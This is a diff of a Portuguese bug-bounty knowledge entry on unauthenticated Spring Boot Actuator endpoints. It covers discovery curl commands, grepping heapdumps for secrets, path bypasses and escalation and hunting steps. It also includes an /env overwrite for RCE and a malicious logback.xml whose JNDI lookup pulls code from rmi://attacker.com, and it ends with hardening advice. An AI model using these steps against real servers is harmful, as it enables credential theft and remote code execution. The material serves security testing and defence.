@@ -10,9 +10,11 @@ vrt_id: "server_security_misconfiguration.sensitive_data_exposure"
 ---
 
 ## Summary
+
 Endpoints do Spring Boot Actuator expostos sem autenticação revelam configurações, variáveis de ambiente, mappings, beans e heap dumps, podendo levar a RCE e roubo de credenciais.
 
 ## Description
+
 O Actuator adiciona endpoints operacionais ao Spring Boot. Se `management.endpoints.web.exposure.include=*` ou o endpoint é exposto publicamente sem segurança, um atacante pode acessar:
 
 - `/actuator/env`: propriedades e variáveis de ambiente (muitas vezes com segredos).
@@ -28,6 +30,7 @@ O Actuator adiciona endpoints operacionais ao Spring Boot. Se `management.endpoi
 Em versões antigas, o `/env` permite sobrescrever propriedades (ex.: `logging.config`) e alcançar RCE. O `/heapdump` é um dos achados mais valiosos em bug bounty porque expõe segredos em texto claro.
 
 ## Impact
+
 - Vazamento de credenciais de banco, chaves de API, tokens e segredos de cloud.
 - RCE via Jolokia, `/env` ou `/refresh` em configurações vulneráveis.
 - Mapeamento interno e descoberta de endpoints administrativos.
@@ -35,6 +38,7 @@ Em versões antigas, o `/env` permite sobrescrever propriedades (ex.: `logging.c
 - Impacto HIGH; CRITICAL quando há heapdump com credenciais ou RCE.
 
 ## Payloads and Bypasses
+
 ```bash
 # Descoberta
 curl -s https://alvo.com/actuator
@@ -122,6 +126,7 @@ strings heapdump.hprof | grep -iE 'password|secret|token|aws_|jdbc:|api[_-]?key'
 ```
 
 Exploração de `/env` para RCE (quando sobrescrita habilitada):
+
 ```json
 POST /actuator/env
 Content-Type: application/json
@@ -129,6 +134,7 @@ Content-Type: application/json
 ```
 
 `logback.xml` malicioso (JNDI):
+
 ```xml
 <configuration>
   <insertFromJNDI env-entry-name="rmi://attacker.com:1099/Exploit" as="x"/>
@@ -136,6 +142,7 @@ Content-Type: application/json
 ```
 
 Bypasses:
+
 ```text
 - Prefixos alternativos e case: /Actuator, /actuator/
 - Extensões: /actuator/env.json, /actuator/env;.js
@@ -148,10 +155,13 @@ Bypasses:
 Casos reais e mentalidade de ataque (RWBH): em aplicações Spring Boot, o padrão é varrer `/actuator`, baixar `/heapdump` e ler `/env`; o atacante usa os segredos do dump para pivotar para cloud e banco.
 
 ## Target Context (Crawler Hints)
+
 - **Parâmetros comuns:** `name`, `value` (POST /env); `endpoint`; headers `X-Forwarded-Prefix`.
 - **Paths comuns:** `/actuator`, `/actuator/env`, `/actuator/heapdump`, `/actuator/mappings`, `/actuator/beans`, `/actuator/httptrace`, `/actuator/loggers`, `/actuator/threaddump`, `/actuator/jolokia`, `/env`, `/heapdump`, `/mappings`, `/beans`, `/trace`.
 - **Sinais:** JSON com `_links`; `whitelabel` error; Spring Boot headers; `management.endpoints.web.exposure.include=*`; heapdump grande.
+
 ## Escalation Techniques
+
 Actuator exposto e o ponto de partida para ataques de alto impacto -- o vazamento de informacao leva a comprometimento real:
 
 - **Credenciais do heapdump para acesso a cloud/banco:** `/actuator/heapdump` contem a heap JVM em texto claro. Extrair com `strings heapdump.hprof | grep -iE 'password|secret|token|aws_|jdbc'` revela credenciais de banco de dados, chaves de API, tokens AWS/GCP/Azure. O atacante usa essas credenciais para pivotar para a infraestrutura de cloud.
@@ -165,6 +175,7 @@ Actuator exposto e o ponto de partida para ataques de alto impacto -- o vazament
 Conforme a mentalidade de escalacao do livro (Cap. 21 -- Information Disclosure), a informacao vazada pelo Actuator deve sempre ser tratada como ponto de partida para ataques de maior impacto, nao como finding isolado.
 
 ## Hunting Methodology
+
 Processo passo a passo para identificar exposicao de Spring Actuator:
 
 1. **Identificar stack Spring Boot:** procurar sinais como pagina de erro `Whitelabel Error Page`, headers `X-Application-Context`, favicon padrao do Spring Boot, ou mensagens de erro com stack traces Java.
@@ -177,6 +188,7 @@ Processo passo a passo para identificar exposicao de Spring Actuator:
 8. **Automatizar:** incluir wordlist de paths do Actuator no fuzzer (abordagem do Cap. 25 do livro). Ferramentas como dirsearch, ffuf ou o proprio CrawlerModule do AnarCry devem incluir essas wordlists.
 
 ## False Positive Indicators
+
 Sinais de que o Actuator detectado **nao representa risco real**:
 
 - **Apenas /health e /info expostos:** se somente esses dois endpoints respondem e retornam informacao generica (status: UP, versao), o risco e INFO, nao HIGH. Esses endpoints sao comumente expostos de proposito para health checks de load balancers.
@@ -199,7 +211,9 @@ Sinais de que o Actuator detectado **nao representa risco real**:
 | CVE-2017-8046 | Spring Data REST | 2017 | RCE via JSON Patch path em PATCH requests -- endpoints descobertos via /actuator/mappings | RCE (JSON Patch) |
 
 ## Recommendation
+
 1. Expor apenas endpoints necessários (`health`, `info`) e desabilitar o resto:
+
 ```yaml
 management:
   endpoints:
@@ -217,12 +231,12 @@ management:
     shutdown:
       enabled: false
 ```
-2. Colocar o Actuator em porta separada, vinculada a localhost/rede interna, com autenticação e mTLS.
-3. Proteger com Spring Security e roles administrativas; nunca deixar público.
-4. Não expor `env`, `heapdump`, `jolokia`, `threaddump`, `mappings`, `beans`, `httptrace` em produção.
-5. Mascarar segredos (`show-values: never`) e usar Secret Manager em vez de variáveis em texto claro.
-6. Bloquear `/actuator` no proxy/WAF como defesa em profundidade.
-7. Atualizar Spring Boot e dependências; versões antigas têm CVEs de Actuator.
-8. Monitorar acessos a `/actuator/*` e downloads de heapdump; alertar imediatamente.
-9. Se houver exposição, rotacionar todos os segredos que possam estar no heap/env.
 
+1. Colocar o Actuator em porta separada, vinculada a localhost/rede interna, com autenticação e mTLS.
+2. Proteger com Spring Security e roles administrativas; nunca deixar público.
+3. Não expor `env`, `heapdump`, `jolokia`, `threaddump`, `mappings`, `beans`, `httptrace` em produção.
+4. Mascarar segredos (`show-values: never`) e usar Secret Manager em vez de variáveis em texto claro.
+5. Bloquear `/actuator` no proxy/WAF como defesa em profundidade.
+6. Atualizar Spring Boot e dependências; versões antigas têm CVEs de Actuator.
+7. Monitorar acessos a `/actuator/*` e downloads de heapdump; alertar imediatamente.
+8. Se houver exposição, rotacionar todos os segredos que possam estar no heap/env.
